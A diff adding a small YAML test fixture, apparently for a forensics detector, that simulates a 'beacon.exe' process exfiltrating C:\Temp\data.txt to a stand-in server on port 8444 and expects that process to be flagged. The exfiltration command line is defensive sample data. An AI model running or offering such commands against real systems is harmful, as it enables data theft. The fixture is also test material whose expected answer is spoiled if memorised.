@@ -1,0 +1,8 @@
+description: C2 channel exfiltration to non-standard port
+artifacts:
+  process:
+    - {pid: 41000, ppid: 1234, name: beacon.exe, create_time: "2026-01-01T12:00:00Z", eprocess_addr: 410000, cmdline: "beacon.exe -exfil C:\\Temp\\data.txt -server 203.0.113.50", image_path: "C:\\Temp\\beacon.exe"}
+  connection:
+    - {owner_pid: 41000, protocol: "TCPv4", local_addr: "10.0.0.5", local_port: 49224, remote_addr: "203.0.113.50", remote_port: 8444, state: "ESTABLISHED"}
+expect:
+  pids: [41000]
